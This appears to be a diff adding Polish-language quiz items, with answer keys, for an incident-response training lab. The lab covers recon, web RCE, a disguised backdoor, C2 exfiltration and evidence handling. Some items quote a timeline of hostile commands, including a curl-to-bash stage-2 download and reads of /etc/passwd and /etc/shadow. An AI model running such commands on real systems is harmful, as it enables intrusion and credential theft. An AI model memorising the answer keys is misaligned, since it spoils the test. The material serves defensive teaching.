+        "C": "Wyłączenie endpointu, reguła D1",
+        "D": "Lista dozwolonych celów, proxy"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Luka.",
+      "code": "Serwer swobodnie łączył się z C2."
+    },
+    {
+      "question": "Manifest SHA-256 dowodów — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Integralność dowodów",
+        "B": "RCE przez endpoint diagnostyczny",
+        "C": "Rekonesans aplikacji",
+        "D": "Zacieranie śladów"
+      },
+      "correct": "A",
+      "explanation": "Dowody.",
+      "code": "Paczka srv-app01-20261205T103845Z.tgz."
+    },
+    {
+      "question": "Manifest SHA-256 dowodów — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Porównanie z kolektorem, ctime logu",
+        "B": "sha256sum -c manifest",
+        "C": "Kolejne żądania, procesy potomne JVM",
+        "D": "Inne żądania z IP, czas, User-Agent"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Dowody.",
+      "code": "Paczka srv-app01-20261205T103845Z.tgz."
+    },
+    {
+      "question": "Manifest SHA-256 dowodów — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Centralne logowanie, alert na rozbieżność",
+        "B": "Alert na serie 404 do znanych ścieżek, WAF",
+        "C": "Przechowywanie poza hostem, łańcuch dowodowy",
+        "D": "Wyłączenie endpointu, reguła D1"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Dowody.",
+      "code": "Paczka srv-app01-20261205T103845Z.tgz."
+    },
+    {
+      "question": "Klucz atakującego na innych serwerach — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "RCE przez endpoint diagnostyczny",
+        "B": "Ruch boczny / szerszy zakres",
+        "C": "Zacieranie śladów",
+        "D": "Rekonesans aplikacji"
+      },
+      "correct": "B",
+      "explanation": "Zakres.",
+      "code": "root@kali w authorized_keys gdzie indziej."
+    },
+    {
+      "question": "Klucz atakującego na innych serwerach — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "osquery authorized_keys na flocie",
+        "B": "Kolejne żądania, procesy potomne JVM",
+        "C": "Porównanie z kolektorem, ctime logu",
+        "D": "Inne żądania z IP, czas, User-Agent"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Zakres.",
+      "code": "root@kali w authorized_keys gdzie indziej."
+    },
+    {
+      "question": "Klucz atakującego na innych serwerach — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Centralne logowanie, alert na rozbieżność",
+        "B": "Wyłączenie endpointu, reguła D1",
+        "C": "Alert na serie 404 do znanych ścieżek, WAF",
+        "D": "Usunięcie wszędzie, przegląd logowań"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Zakres.",
+      "code": "root@kali w authorized_keys gdzie indziej."
+    },
+    {
+      "question": "Jaki był wektor wejścia w labie?",
+      "options": {
+        "A": "RCE przez /debug?cmd=",
+        "B": "Phishing",
+        "C": "Słabe hasło SSH",
+        "D": "USB"
+      },
+      "correct": "A",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Ile żądań rekonesansu (404) wysłał atakujący?",
+      "options": {
+        "A": "8",
+        "B": "6",
+        "C": "5",
+        "D": "7"
+      },
+      "correct": "B",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Ile wpisów atakującego brakowało w lokalnym logu?",
+      "options": {
+        "A": "10",
+        "B": "7",
+        "C": "8",
+        "D": "9"
+      },
+      "correct": "C",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Ile wpisów miał kolektor?",
+      "options": {
+        "A": "67",
+        "B": "64",
+        "C": "66",
+        "D": "65"
+      },
+      "correct": "D",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Ile bajtów wysłano w POST do C2?",
+      "options": {
+        "A": "509",
+        "B": "510",
+        "C": "507",
+        "D": "508"
+      },
+      "correct": "D",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Jaki port otwierały tylne drzwi?",
+      "options": {
+        "A": "8000",
+        "B": "31337",
+        "C": "22",
+        "D": "8080"
+      },
+      "correct": "B",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Gdzie leżał plik tylnych drzwi?",
+      "options": {
+        "A": "/var/tmp/.kw",
+        "B": "/usr/sbin/kworker",
+        "C": "/dev/shm/.kw",
+        "D": "/proc/kworker"
+      },
+      "correct": "A",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Co zdradza proces udający wątek jądra?",
+      "options": {
+        "A": "Użytkownika root",
+        "B": "Wysokie PID",
+        "C": "Ma /proc/PID/exe w przestrzeni użytkownika",
+        "D": "Nazwę w nawiasach"
+      },
+      "correct": "C",
+      "explanation": "Detekcja."
+    },
+    {
+      "question": "Jaki dokument opisuje kolejność ulotności dowodów?",
+      "options": {
+        "A": "RFC 3227",
+        "B": "RFC 1918",
+        "C": "RFC 7231",
+        "D": "RFC 5424"
+      },
+      "correct": "A",
+      "explanation": "DFIR."
+    },
+    {
+      "question": "Który standard NIST opisuje obsługę incydentów?",
+      "options": {
+        "A": "SP 800-207",
+        "B": "SP 800-53",
+        "C": "SP 800-61",
+        "D": "SP 800-63"
+      },
+      "correct": "C",
+      "explanation": "IR."
+    },
+    {
+      "question": "Co zbiera się najpierw w triage?",
+      "options": {
+        "A": "Obraz dysku",
+        "B": "Konfigurację DNS",
+        "C": "Kopie logów",
+        "D": "Procesy i połączenia (ulotne)"
+      },
+      "correct": "D",
+      "explanation": "DFIR."
+    },
+    {
+      "question": "Po co manifest SHA-256 dowodów?",
+      "options": {
+        "A": "Kompresja",
+        "B": "Dowód integralności i łańcucha dowodowego",
+        "C": "Szyfrowanie",
+        "D": "Szybsze kopiowanie"
+      },
+      "correct": "B",
+      "explanation": "Dowody."
+    },
+    {
+      "question": "Ile trafień miała detekcja D1 na ruchu legalnym?",
+      "options": {
+        "A": "0",
+        "B": "10",
+        "C": "3",
+        "D": "1"
+      },
+      "correct": "A",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Co zrobić z sekretami z wycieku?",
+      "options": {
+        "A": "Usunąć logi",
+        "B": "Nic",
+        "C": "Zmienić nazwę pliku",
+        "D": "Rotować wszystkie"
+      },
+      "correct": "D",
+      "explanation": "Odtworzenie."
+    },
+    {
+      "question": "Jak zabić tylne drzwi pewnie?",
+      "options": {
+        "A": "pkill po nazwie kworker",
+        "B": "reboot",
+        "C": "Po ścieżce /proc/PID/exe",
+        "D": "killall python"
+      },
+      "correct": "C",
+      "explanation": "Ograniczenie."
+    },
+    {
+      "question": "Dlaczego noexec na /dev/shm nie zatrzymał etapu 2?",
+      "options": {
+        "A": "Bo plik był w /tmp",
+        "B": "Skrypt uruchomiono przez interpreter (bash plik)",
+        "C": "noexec nie działa",
+        "D": "Bo był SUID"
+      },
+      "correct": "B",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Co oznacza timestomping crona w labie?",
+      "options": {
+        "A": "mtime podrobiony na 2025-06-02, ctime z dnia ataku",
+        "B": "Błąd zegara",
+        "C": "Plik z pakietu",
+        "D": "Brak zmian"
+      },
+      "correct": "A",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Kiedy przeprowadzić ponowny triage?",
+      "options": {
+        "A": "Tylko przed atakiem",
+        "B": "Po oczyszczeniu — weryfikacja",
+        "C": "Tylko na prośbę audytora",
+        "D": "Nigdy"
+      },
+      "correct": "B",
+      "explanation": "Weryfikacja."
+    },
+    {
+      "question": "Która warstwa z rozdziału zablokowałaby powłokę po RCE?",
+      "options": {
+        "A": "FIM (19/06)",
+        "B": "rsyslog (19/02)",
+        "C": "lastb",
+        "D": "MAC/Landlock (19/07)"
+      },
+      "correct": "D",
+      "explanation": "Obrona."
+    },
+    {
+      "question": "Co zatrzymałoby wyciek do C2?",
+      "options": {
+        "A": "Więcej RAM",
+        "B": "Logi debug",
+        "C": "Filtrowanie ruchu wychodzącego",
+        "D": "Restart aplikacji"
+      },
+      "correct": "C",
+      "explanation": "Obrona."
+    },
+    {
+      "question": "Która technika MITRE to exploit aplikacji publicznej?",
+      "options": {
+        "A": "T1190",
+        "B": "T1041",
+        "C": "T1105",
+        "D": "T1036"
+      },
+      "correct": "A",
+      "explanation": "MITRE.",
+      "code": "Oś czasu z labu:\n10:38:36  web  127.0.0.66 GET /actuator/health → 404\n10:38:36  web  127.0.0.66 GET /actuator/env → 404\n10:38:36  web  127.0.0.66 GET /.env → 404\n10:38:36  web  127.0.0.66 GET /admin → 404\n10:38:36  web  127.0.0.66 GET /api/v1/users → 404\n10:38:36  web  127.0.0.66 GET /swagger-ui.html → 404\n10:38:37  web  127.0.0.66 GET /debug?cmd=id → 200\n10:38:37  web  127.0.0.66 GET /debug?cmd=uname -a; cat /etc/passwd | head -3 → 200\n10:38:38  web  127.0.0.66 GET /debug?cmd=curl -s http://127.0.0.77:8000/s.sh -o /dev/shm/.s; bash /dev/shm/.s → 200\n10:38:38  plik /dev/shm/.s\n10:38:38  plik /etc/cron.d/php-sessionclean [timestomp mtime=2025-06-02]\n10:38:38  plik /root/.ssh/authorized_keys\n10:38:38  plik /var/tmp/.kw\nZmapuj etapy na MITRE ATT&CK i wskaż dowód każdego."
+    },
+    {
+      "question": "Która technika to wyciek kanałem C2?",
+      "options": {
+        "A": "T1190",
+        "B": "T1053.003",
+        "C": "T1041",
+        "D": "T1595"
+      },
+      "correct": "C",
+      "explanation": "MITRE.",
+      "code": "Oś czasu z labu:\n10:38:36  web  127.0.0.66 GET /actuator/health → 404\n10:38:36  web  127.0.0.66 GET /actuator/env → 404\n10:38:36  web  127.0.0.66 GET /.env → 404\n10:38:36  web  127.0.0.66 GET /admin → 404\n10:38:36  web  127.0.0.66 GET /api/v1/users → 404\n10:38:36  web  127.0.0.66 GET /swagger-ui.html → 404\n10:38:37  web  127.0.0.66 GET /debug?cmd=id → 200\n10:38:37  web  127.0.0.66 GET /debug?cmd=uname -a; cat /etc/passwd | head -3 → 200\n10:38:38  web  127.0.0.66 GET /debug?cmd=curl -s http://127.0.0.77:8000/s.sh -o /dev/shm/.s; bash /dev/shm/.s → 200\n10:38:38  plik /dev/shm/.s\n10:38:38  plik /etc/cron.d/php-sessionclean [timestomp mtime=2025-06-02]\n10:38:38  plik /root/.ssh/authorized_keys\n10:38:38  plik /var/tmp/.kw\nZmapuj etapy na MITRE ATT&CK i wskaż dowód każdego."
+    },
+    {
+      "question": "Ile wpisów atakującego zostało lokalnie?",
+      "options": {
+        "A": "9",
+        "B": "0",
+        "C": "2",
+        "D": "1"
+      },
+      "correct": "D",
+      "explanation": "Lab.",
+      "code": "Lokalny log ma 57 wpisów, kolektor 65. Brakuje 8 z 9 żądań atakującego. Wyjaśnij, co się stało i dlaczego jedno żądanie przetrwało."
+    },
+    {
+      "question": "Co jest źródłem prawdy o żądaniach?",
+      "options": {
+        "A": "Pamięć aplikacji",
+        "B": "Kolektor centralny",
+        "C": "bash_history",
+        "D": "Lokalny access.log"
+      },
+      "correct": "B",
+      "explanation": "Dowody.",
+      "code": "Lokalny log ma 57 wpisów, kolektor 65. Brakuje 8 z 9 żądań atakującego. Wyjaśnij, co się stało i dlaczego jedno żądanie przetrwało."
+    },
+    {
+      "question": "Czy prawdziwy wątek jądra ma /proc/PID/exe?",
+      "options": {
+        "A": "Tylko kworker",
+        "B": "Tylko root",
+        "C": "Tak, zawsze",
+        "D": "Nie"
+      },
+      "correct": "D",
+      "explanation": "Analiza.",
+      "code": "Proces: pid 4448, argv[0] „[kworker/u8:2-events]”, comm „.kw”, exe /var/tmp/.kw. Udowodnij, że to podróbka, i opisz bezpieczne postępowanie."
+    },
+    {
+      "question": "Jak skopiować działający plik tylnych drzwi jako dowód?",
+      "options": {
+        "A": "cat /proc/PID/comm",
+        "B": "cp /proc/PID/exe",
+        "C": "ps aux",
+        "D": "ss -p"
+      },
+      "correct": "B",
+      "explanation": "DFIR.",
+      "code": "Proces: pid 4448, argv[0] „[kworker/u8:2-events]”, comm „.kw”, exe /var/tmp/.kw. Udowodnij, że to podróbka, i opisz bezpieczne postępowanie."
+    },
+    {
+      "question": "Ile trafień D1 dało na ruchu legalnym?",
+      "options": {
+        "A": "0",
+        "B": "1",
+        "C": "3",
+        "D": "6"
+      },
+      "correct": "A",
+      "explanation": "Lab.",
+      "code": "Napisz i przetestuj (opisowo) 3 detekcje z labu: dodatni i ujemny przypadek dla każdej."
+    },
+    {
+      "question": "Co jest testem ujemnym dla D2?",
+      "options": {
+        "A": "Plik crona",
+        "B": "Atakowany host",
+        "C": "Czysty host po oczyszczeniu",
+        "D": "Ruch z C2"
+      },
+      "correct": "C",
+      "explanation": "Testy.",
+      "code": "Napisz i przetestuj (opisowo) 3 detekcje z labu: dodatni i ujemny przypadek dla każdej."
+    },
+    {
+      "question": "Na czym prowadzić analizę?",
+      "options": {
+        "A": "Na oryginale",
+        "B": "Na zrzucie ekranu",
+        "C": "Na kopii roboczej",
+        "D": "Na żywym hoście zawsze"
+      },
+      "correct": "C",
+      "explanation": "Dowody.",
+      "code": "Paczka dowodów: srv-app01-20261205T103845Z.tgz (SHA-256 5bde798f14e444c2…), manifest 19 plików. Opisz, jak zachować jej wartość dowodową od zebrania do raportu."
+    },
+    {
+      "question": "Co potwierdza integralność przed raportem?",
+      "options": {
+        "A": "sha256sum -c manifest",
+        "B": "ls -l",
+        "C": "data utworzenia",
+        "D": "rozmiar pliku"
+      },
+      "correct": "A",
+      "explanation": "Dowody.",
+      "code": "Paczka dowodów: srv-app01-20261205T103845Z.tgz (SHA-256 5bde798f14e444c2…), manifest 19 plików. Opisz, jak zachować jej wartość dowodową od zebrania do raportu."
+    },
+    {
+      "question": "Który element wycieku wymaga rotacji w bazie danych?",
+      "options": {
+        "A": "Klucz root@kali",
+        "B": "Hasło z application.properties",
+        "C": "Port 31337",
+        "D": "Plik crona"
+      },
+      "correct": "B",
+      "explanation": "Odtworzenie.",
+      "code": "Wyciek: pcap 747 B do 127.0.0.77:8000, C2 przyjął 508 B (tar: application.properties, /etc/shadow, /root/.ssh). Oceń skutki i zaplanuj odtworzenie."
+    },
+    {
+      "question": "Skąd różnica bajtów pcap vs C2?",
+      "options": {
+        "A": "Błąd pcap",
+        "B": "Kompresja TLS",
+        "C": "Utrata pakietów",
+        "D": "Nagłówki HTTP i żądanie GET"
+      },
+      "correct": "D",
+      "explanation": "Analiza.",
+      "code": "Wyciek: pcap 747 B do 127.0.0.77:8000, C2 przyjął 508 B (tar: application.properties, /etc/shadow, /root/.ssh). Oceń skutki i zaplanuj odtworzenie."
+    },
+    {
+      "question": "Która warstwa przerywa atak najwcześniej?",
+      "options": {
+        "A": "Rotacja haseł",
+        "B": "Brak /debug w produkcji (przegląd kodu)",
+        "C": "Centralne logi",
+        "D": "FIM"
+      },
+      "correct": "B",
+      "explanation": "Obrona.",
+      "code": "Wskaż 5 warstw obrony z rozdziału 19, które przerwałyby ten atak, i miejsce w łańcuchu, w którym zadziałałaby każda."
+    },
+    {
+      "question": "Co dałby egress filtering?",
+      "options": {
+        "A": "Nic",
+        "B": "Brak RCE",
+        "C": "Brak pobrania etapu 2 i wycieku do C2",
+        "D": "Brak rekonesansu"
+      },
+      "correct": "C",
+      "explanation": "Obrona.",
+      "code": "Wskaż 5 warstw obrony z rozdziału 19, które przerwałyby ten atak, i miejsce w łańcuchu, w którym zadziałałaby każda."
+    },
+    {
+      "question": "Co przed ograniczeniem?",
+      "options": {
+        "A": "Triage ulotnych dowodów",
+        "B": "Usunięcie logów",
+        "C": "Aktualizacja systemu",
+        "D": "Reboot"
+      },
+      "correct": "A",
+      "explanation": "Procedura.",
+      "code": "Opracuj plan pierwszych 60 minut reakcji po alercie D1 (zgodnie z kolejnością ulotności)."
+    },
+    {
+      "question": "Który IOC sprawdzić na innych hostach?",
+      "options": {
+        "A": "Plik /etc/hostname",
+        "B": "Port 8080",
+        "C": "Wersja JDK",
+        "D": "Klucz root@kali i cron php-sessionclean"
+      },
+      "correct": "D",
+      "explanation": "Zakres.",
+      "code": "Opracuj plan pierwszych 60 minut reakcji po alercie D1 (zgodnie z kolejnością ulotności)."
+    },
+    {
+      "question": "Ile 404 wysłał atakujący w labie?",
+      "options": {
+        "A": "8",
+        "B": "6",
+        "C": "5",
+        "D": "7"
+      },
+      "correct": "B",
+      "explanation": "Lab.",
+      "code": "Atak zaczął się od 6 żądań 404. Zaprojektuj detekcję rekonesansu aplikacji i oceń jej wartość."
+    },
+    {
+      "question": "Kiedy alert rekonesansu staje się krytyczny?",
+      "options": {
+        "A": "Przy 1 błędzie 404",
+        "B": "Zawsze",
+        "C": "Nigdy",
+        "D": "Gdy to samo IP dostaje 200 na nietypowy endpoint"
+      },
+      "correct": "D",
+      "explanation": "Korelacja.",
+      "code": "Atak zaczął się od 6 żądań 404. Zaprojektuj detekcję rekonesansu aplikacji i oceń jej wartość."
+    },
+    {
+      "question": "Co pozwoliło odtworzyć przebieg mimo czyszczenia logów?",
+      "options": {
+        "A": "Zrzut ekranu",
+        "B": "Pamięć serwera po reboot",
+        "C": "Centralne logi i monitoring sieci",
+        "D": "Lokalny access.log"
+      },
+      "correct": "C",
+      "explanation": "Raport.",
+      "code": "Przygotuj streszczenie incydentu dla kierownictwa (5 zdań, bez żargonu)."
+    },
+    {
+      "question": "Główna przyczyna incydentu?",
+      "options": {
+        "A": "Zapomniana funkcja diagnostyczna + pełne uprawnienia aplikacji",
+        "B": "Awaria dysku",
+        "C": "Stara przeglądarka",
+        "D": "Brak RAM"
+      },
+      "correct": "A",
+      "explanation": "Raport.",
+      "code": "Przygotuj streszczenie incydentu dla kierownictwa (5 zdań, bez żargonu)."
+    }
+  ]
 }
